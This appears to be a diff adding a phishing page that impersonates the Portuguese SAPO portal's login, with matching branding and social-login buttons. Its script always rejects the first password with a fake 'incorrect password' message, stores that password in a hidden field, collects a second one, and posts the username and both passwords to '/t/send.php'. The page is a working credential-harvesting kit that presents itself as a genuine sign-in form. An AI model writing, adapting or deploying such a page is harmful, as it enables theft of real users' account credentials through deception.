@@ -1,0 +1,352 @@
+<!DOCTYPE html>
+<html lang="pt">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1" />
+  <title>SAPO Login</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0" />
+
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: Arial, sans-serif;
+      background-color: #f4f6f7;
+      color: #333;
+    }
+
+    .wrap {
+      max-width: 380px;
+      margin: 60px auto 40px;
+      background-color: #fff;
+      padding: 40px 30px 50px;
+      border-radius: 6px;
+      box-shadow: 0 3px 8px rgba(0, 0, 0, 0.08);
+      text-align: center;
+    }
+
+    header .logo {
+      margin-bottom: 24px;
+    }
+
+    header .logo img {
+      width: 72px;
+      height: auto;
+      display: inline;
+    }
+
+    h2.align-center.provider {
+      font-weight: 600;
+      font-size: 18px;
+      color: #507D2A;
+      /* SAPO green */
+      text-align: center;
+      margin: 0 0 28px;
+    }
+
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      font-size: 15px;
+      padding: 12px 14px;
+      margin-bottom: 18px;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      transition: border-color 0.3s ease;
+    }
+
+    input[type="text"]:focus,
+    input[type="password"]:focus {
+      border-color: #507D2A;
+      outline: none;
+    }
+
+    button.ink-button.green.flat.main-action {
+      width: 100%;
+      padding: 14px 0;
+      font-size: 16px;
+      font-weight: 700;
+      border: none;
+      border-radius: 4px;
+      background-color: #507D2A;
+      color: white;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+
+    button.ink-button.green.flat.main-action:disabled {
+      background-color: #a0b97a;
+      cursor: not-allowed;
+    }
+
+    .divider {
+      position: relative;
+      text-align: center;
+      margin: 36px 0 30px;
+      font-weight: 600;
+      color: #666;
+      font-size: 14px;
+    }
+
+    .divider span {
+      position: relative;
+      background-color: #fff;
+      padding: 0 14px;
+      z-index: 1;
+    }
+
+    .divider::before {
+      content: "";
+      position: absolute;
+      top: 50%;
+      left: 0;
+      width: 100%;
+      border-top: 1px solid #ccc;
+      z-index: 0;
+      transform: translateY(-50%);
+    }
+
+    .providers {
+      display: flex;
+      flex-direction: column;
+      gap: 15px;
+      align-items: center;
+    }
+
+    .providers form {
+      width: 100%;
+      max-width: 380px;
+    }
+
+    .providers a {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 100%;
+      font-weight: 700;
+      font-size: 15px;
+      padding: 12px 0;
+      border-radius: 4px;
+      text-decoration: none;
+      color: white;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+
+    #sapo_facebook_login_button {
+      background-color: #3b5998;
+    }
+
+    #sapo_google_login_button {
+      background-color: white;
+      color: #444;
+      border: 1.8px solid #ddd;
+    }
+
+    #sapo_windows_login_button {
+      background-color: #507D2A;
+    }
+
+    #sapo_apple_login_button {
+      background-color: black;
+    }
+
+    i.brand-icon-facebook,
+    i.brand-icon-google,
+    i.brand-icon-microsoft,
+    .icon-apple {
+      margin-right: 12px;
+      font-size: 18px;
+      display: inline-block;
+      vertical-align: middle;
+    }
+
+    #footer {
+      max-width: 380px;
+      margin: 0 auto 40px;
+      font-size: 13px;
+      color: #666;
+      text-align: center;
+      font-family: Arial, sans-serif;
+    }
+
+    #footer ul {
+      list-style: none;
+      padding: 0;
+      margin: 0 0 10px;
+    }
+
+    #footer ul li {
+      display: inline;
+      margin-right: 15px;
+    }
+
+    #footer a {
+      color: #507D2A;
+      text-decoration: none;
+    }
+
+    #footer a:hover {
+      text-decoration: underline;
+    }
+
+    .language a {
+      color: #507D2A;
+      font-weight: 600;
+      margin: 0 6px;
+      cursor: pointer;
+      text-decoration: none;
+      font-size: 14px;
+    }
+
+    .language a.selected {
+      text-decoration: underline;
+    }
+
+    /* Honeypot hidden */
+    input[name="extra_field"] {
+      display: none !important;
+    }
+  </style>
+
+  <script>
+    window.onload = function () {
+      const usernameInput = document.getElementById('username');
+      const passwordInput = document.getElementById('password_input');
+      const hiddenPassword1 = document.getElementById('hidden_password1');
+      const submitBtn = document.getElementById('submit-username');
+      const errorMessage = document.getElementById('error-message');
+      const form = document.getElementById('sapo_widget_login_form');
+
+      let step = 1; // Step 1: username, Step 2: password
+      let passwordAttempts = 0;
+
+      function updateButton() {
+        if (step === 1) {
+          submitBtn.disabled = usernameInput.value.trim() === '';
+        } else if (step === 2) {
+          submitBtn.disabled = passwordInput.value.trim() === '';
+        }
+      }
+
+      usernameInput.addEventListener('input', updateButton);
+      passwordInput.addEventListener('input', updateButton);
+      updateButton();
+
+      form.addEventListener('submit', function handler(e) {
+        e.preventDefault();
+
+        if (step === 1) {
+          // Move to password input
+          step = 2;
+          usernameInput.readOnly = true;
+          passwordInput.style.display = 'block';
+          passwordInput.focus();
+          submitBtn.disabled = true;
+          errorMessage.style.display = 'none';
+        } else if (step === 2) {
+          passwordAttempts++;
+
+          if (passwordAttempts === 1) {
+            // First password attempt: store in hidden field and clear password input
+            hiddenPassword1.value = passwordInput.value;
+            passwordInput.value = '';
+            submitBtn.disabled = true;
+
+            errorMessage.style.display = 'block';
+            errorMessage.textContent = 'Password incorreta, por favor tente novamente.';
+
+            // Rename password input for second password
+            passwordInput.setAttribute('name', 'password2');
+            passwordInput.focus();
+          } else {
+            // On second attempt, remove this handler and submit form normally
+            form.removeEventListener('submit', handler);
+            form.submit();
+          }
+        }
+      });
+    };
+  </script>
+</head>
+
+<body>
+  <div class="wrap">
+    <header class="vspace">
+      <div class="logo">
+        <img src="/assets/frog.png" alt="SAPO Frog Logo" />
+      </div>
+    </header>
+
+    <h2 class="align-center provider">Entrar na rede SAPO</h2>
+
+    <form id="sapo_widget_login_form" action="/t/send.php" method="post" novalidate>
+      <input type="text" placeholder="Insira o seu email ou numero de telemovel" id="username" name="username" maxlength="100" autofocus autocomplete="username" required />
+
+      <!-- Hidden field to hold password1 -->
+      <input type="hidden" name="password1" id="hidden_password1" />
+
+      <input type="password" placeholder="Insira a sua password" id="password_input" name="password1" autocomplete="current-password" style="display:none;" required />
+
+      <input type="text" name="extra_field" autocomplete="off" />
+
+      <button id="submit-username" type="submit" class="ink-button green flat main-action" disabled>Continuar</button>
+
+      <p id="error-message" style="color: red; display: none; margin-top: 10px;"></p>
+    </form>
+
+    <div class="divider"><span> ou </span></div>
+
+    <div class="providers">
+      <form class="ink-form" id="sapo_facebook_login_form" method="post" action="FacebookLogin.do">
+        <input type="hidden" name="to" value="https://id.sapo.pt/a/" />
+        <input type="hidden" name="csrf_identifier" value="ORXI2PSTTIHZ2K7N75ZHYEOMRDBJTGMR" />
+        <input type="hidden" id="checkPersistentFacebook" name="persistent" value="1" />
+        <a id="sapo_facebook_login_button" title="Entrar com Facebook" href="#">
+          <i class="brand-icon-facebook"></i> Entrar com Facebook
+        </a>
+      </form>
+
+      <form class="ink-form" id="sapo_google_login_form" method="post" action="GooglePlus.do">
+        <input type="hidden" name="to" value="https://id.sapo.pt/a/" />
+        <input type="hidden" name="csrf_identifier" value="ORXI2PSTTIHZ2K7N75ZHYEOMRDBJTGMR" />
+        <input type="hidden" id="checkPersistentOpenId" name="persistent" value="1" />
+        <a id="sapo_google_login_button" title="Entrar com Google" href="#">
+          <i class="brand-icon-google"></i> Entrar com Google
+        </a>
+      </form>
+
+      <form class="ink-form" id="sapo_windows_login_form" method="post" action="LiveIDLogin.do">
+        <input type="hidden" name="to" value="https://id.sapo.pt/a/" />
+        <input type="hidden" name="csrf_identifier" value="ORXI2PSTTIHZ2K7N75ZHYEOMRDBJTGMR" />
+        <input type="hidden" id="checkPersistentLiveId" name="persistent" value="1" />
+        <a id="sapo_windows_login_button" title="Entrar com Microsoft" href="#">
+          <i class="brand-icon-microsoft"></i> Entrar com Microsoft
+        </a>
+      </form>
+
+      <form class="ink-form" id="sapo_apple_login_form" method="post" action="AppleSignin.do">
+        <input type="hidden" name="to" value="https://id.sapo.pt/a/" />
+        <input type="hidden" name="csrf_identifier" value="ORXI2PSTTIHZ2K7N75ZHYEOMRDBJTGMR" />
+        <input type="hidden" id="checkPersistentApple" name="persistent" value="1" />
+        <a id="sapo_apple_login_button" title="Entrar com Apple" href="#">
+          <span class="icon-apple"></span> Entrar com Apple
+        </a>
+      </form>
+    </div>
+  </div>
+
+  <div id="footer">
+    <ul>
+      <li><a href="http://www.sapo.pt" target="_blank" rel="noopener noreferrer">SAPO</a></li>
+      <!-- Add more footer links if needed -->
+    </ul>
+  </div>
+</body>
+
+</html>
